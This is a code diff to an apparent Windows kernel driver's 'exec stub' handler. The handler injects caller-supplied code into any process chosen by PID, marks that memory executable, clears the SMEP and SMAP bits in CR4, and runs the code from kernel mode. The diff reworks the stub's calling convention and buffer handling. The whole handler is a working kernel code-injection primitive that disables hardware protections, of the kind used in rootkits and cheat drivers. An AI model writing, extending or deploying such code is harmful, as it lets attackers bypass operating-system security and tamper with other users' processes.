@@ -139,9 +139,9 @@ static NTSTATUS HandleWrite(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR Bytes
     return status;
 }
 
-/* ---- exec stub ---- */
+/* ---- exec stub (single-arg fused-buffer ABI) ---- */
 
-typedef ULONGLONG (NTAPI *STUB_FN)(void* output, ULONG outputSize);
+typedef NTSTATUS (NTAPI *STUB_FN)(void* param);
 
 static NTSTATUS HandleExecStub(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR Bytes)
 {
@@ -159,26 +159,34 @@ static NTSTATUS HandleExecStub(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR By
         return STATUS_INVALID_PARAMETER;
     if (req->EntryOffset >= req->StubSize)
         return STATUS_INVALID_PARAMETER;
-    if (inLen < sizeof(EXEC_REQUEST) + req->StubSize)
+    if (inLen < sizeof(EXEC_REQUEST) + req->StubSize + req->OutputSize)
         return STATUS_BUFFER_TOO_SMALL;
     if (outLen < req->OutputSize)
         return STATUS_BUFFER_TOO_SMALL;
 
     ULONG pid        = req->ProcessId;
     ULONG stubSize   = req->StubSize;
-    ULONG outputSize = req->OutputSize;
+    ULONG ctxSize    = req->OutputSize;
+    ULONG entryOff   = req->EntryOffset;
     PUCHAR stubSrc   = (PUCHAR)(req + 1);
+    PUCHAR ctxSrc    = stubSrc + stubSize;
 
-    /* copy stub to non-paged pool before we overwrite SystemBuffer */
+    /* copy stub + ctx to non-paged pool before we overwrite SystemBuffer */
     PUCHAR stubCopy = (PUCHAR)ExAllocatePool2(POOL_FLAG_NON_PAGED, stubSize, 'butS');
-    if (!stubCopy)
+    PUCHAR ctxCopy  = (PUCHAR)ExAllocatePool2(POOL_FLAG_NON_PAGED, ctxSize, 'xtcS');
+    if (!stubCopy || !ctxCopy) {
+        if (stubCopy) ExFreePoolWithTag(stubCopy, 'butS');
+        if (ctxCopy)  ExFreePoolWithTag(ctxCopy, 'xtcS');
         return STATUS_INSUFFICIENT_RESOURCES;
+    }
     RtlCopyMemory(stubCopy, stubSrc, stubSize);
+    RtlCopyMemory(ctxCopy, ctxSrc, ctxSize);
 
     PEPROCESS process = NULL;
     NTSTATUS status = PsLookupProcessByProcessId((HANDLE)(ULONG_PTR)pid, &process);
     if (!NT_SUCCESS(status)) {
         ExFreePoolWithTag(stubCopy, 'butS');
+        ExFreePoolWithTag(ctxCopy, 'xtcS');
         return status;
     }
 
@@ -187,10 +195,11 @@ static NTSTATUS HandleExecStub(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR By
     if (!NT_SUCCESS(status)) {
         ObDereferenceObject(process);
         ExFreePoolWithTag(stubCopy, 'butS');
+        ExFreePoolWithTag(ctxCopy, 'xtcS');
         return status;
     }
 
-    /* ---- allocate stub VA in target (PASSIVE_LEVEL) ---- */
+    /* allocate stub VA in target */
     PVOID stubVa = NULL;
     SIZE_T stubRegion = stubSize;
     status = ZwAllocateVirtualMemory(hProcess, &stubVa, 0, &stubRegion,
@@ -198,7 +207,7 @@ static NTSTATUS HandleExecStub(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR By
     if (!NT_SUCCESS(status))
         goto cleanup_handle;
 
-    /* write stub code into target VA */
+    /* write stub code */
     SIZE_T written = 0;
     __try {
         status = MmCopyVirtualMemory(
@@ -212,82 +221,75 @@ static NTSTATUS HandleExecStub(PIRP Irp, PIO_STACK_LOCATION Stack, PULONG_PTR By
         goto cleanup_stub;
 
     /* make stub executable */
-    PVOID protBase = stubVa;
-    SIZE_T protSize = stubRegion;
-    ULONG oldProt = 0;
-    status = ZwProtectVirtualMemory(hProcess, &protBase, &protSize,
-                                    PAGE_EXECUTE_READ, &oldProt);
+    {
+        PVOID protBase = stubVa;
+        SIZE_T protSize = stubRegion;
+        ULONG oldProt = 0;
+        status = ZwProtectVirtualMemory(hProcess, &protBase, &protSize,
+                                        PAGE_EXECUTE_READ, &oldProt);
+    }
     if (!NT_SUCCESS(status))
         goto cleanup_stub;
 
-    /* allocate output VA in target */
-    PVOID outVa = NULL;
-    SIZE_T outRegion = outputSize;
-    status = ZwAllocateVirtualMemory(hProcess, &outVa, 0, &outRegion,
+    /* allocate ctx VA in target (this IS the fused buffer — ctx + out) */
+    PVOID ctxVa = NULL;
+    SIZE_T ctxRegion = ctxSize;
+    status = ZwAllocateVirtualMemory(hProcess, &ctxVa, 0, &ctxRegion,
                                      MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!NT_SUCCESS(status))
         goto cleanup_stub;
 
-    /* init output VA: copy caller's data if present, otherwise zero */
-    {
-        PUCHAR initBuf = (PUCHAR)ExAllocatePool2(POOL_FLAG_NON_PAGED, outputSize, 'tinI');
-        if (!initBuf) { status = STATUS_INSUFFICIENT_RESOURCES; goto cleanup_out; }
-        RtlZeroMemory(initBuf, outputSize);
-        ULONG initAvail = inLen - sizeof(EXEC_REQUEST) - stubSize;
-        if (initAvail > 0 && initAvail <= outputSize)
-            RtlCopyMemory(initBuf, stubSrc + stubSize, initAvail);
-        __try {
-            MmCopyVirtualMemory(PsGetCurrentProcess(), initBuf,
-                                process, outVa, outputSize, KernelMode, &written);
-        } __except (EXCEPTION_EXECUTE_HANDLER) {
-            /* init-write failed; stub runs on zeroed output — non-fatal */
-        }
-        ExFreePoolWithTag(initBuf, 'tinI');
+    /* write ctx data into target */
+    __try {
+        status = MmCopyVirtualMemory(
+            PsGetCurrentProcess(), ctxCopy,
+            process, ctxVa,
+            ctxSize, KernelMode, &written);
+    } __except (EXCEPTION_EXECUTE_HANDLER) {
+        status = GetExceptionCode();
     }
+    if (!NT_SUCCESS(status))
+        goto cleanup_ctx;
 
-    /* ---- attach and execute ---- */
+    /* ---- attach and execute at PASSIVE_LEVEL ---- */
     {
         KAPC_STATE apcState;
         KeStackAttachProcess(process, &apcState);
 
         ULONG_PTR cr4 = __readcr4();
-        BOOLEAN smap = (cr4 >> 21) & 1;
-        BOOLEAN smep = (cr4 >> 20) & 1;
+        BOOLEAN clearBits = ((cr4 >> 20) & 1) || ((cr4 >> 21) & 1);
 
-        KIRQL oldIrql;
-        KeRaiseIrql(APC_LEVEL, &oldIrql);
-        if (smep || smap)
+        if (clearBits)
             __writecr4(cr4 & ~((1ULL << 20) | (1ULL << 21)));
 
         status = STATUS_SUCCESS;
         __try {
-            ((STUB_FN)((ULONG_PTR)stubVa + req->EntryOffset))(outVa, outputSize);
+            ((STUB_FN)((ULONG_PTR)stubVa + entryOff))(ctxVa);
         } __except (EXCEPTION_EXECUTE_HANDLER) {
             status = GetExceptionCode();
         }
 
-        /* copy output while SMAP is still cleared — outVa is user VA */
+        /* always restore cr4 */
+        if (clearBits)
+            __writecr4(cr4);
+
+        /* copy ctx back while still attached */
         if (NT_SUCCESS(status)) {
             __try {
-                RtlCopyMemory(Irp->AssociatedIrp.SystemBuffer, outVa, outputSize);
-                *Bytes = outputSize;
+                RtlCopyMemory(Irp->AssociatedIrp.SystemBuffer, ctxVa, ctxSize);
+                *Bytes = ctxSize;
             } __except (EXCEPTION_EXECUTE_HANDLER) {
                 status = GetExceptionCode();
             }
         }
 
-        if (smep || smap)
-            __writecr4(cr4);
-        KeLowerIrql(oldIrql);
-
         KeUnstackDetachProcess(&apcState);
     }
 
-    /* ---- cleanup (back at PASSIVE_LEVEL) ---- */
-cleanup_out:
+cleanup_ctx:
     {
         SIZE_T freeSize = 0;
-        ZwFreeVirtualMemory(hProcess, &outVa, &freeSize, MEM_RELEASE);
+        ZwFreeVirtualMemory(hProcess, &ctxVa, &freeSize, MEM_RELEASE);
     }
 
 cleanup_stub:
@@ -300,6 +302,7 @@ cleanup_handle:
     ZwClose(hProcess);
     ObDereferenceObject(process);
     ExFreePoolWithTag(stubCopy, 'butS');
+    ExFreePoolWithTag(ctxCopy, 'xtcS');
     return status;
 }
 
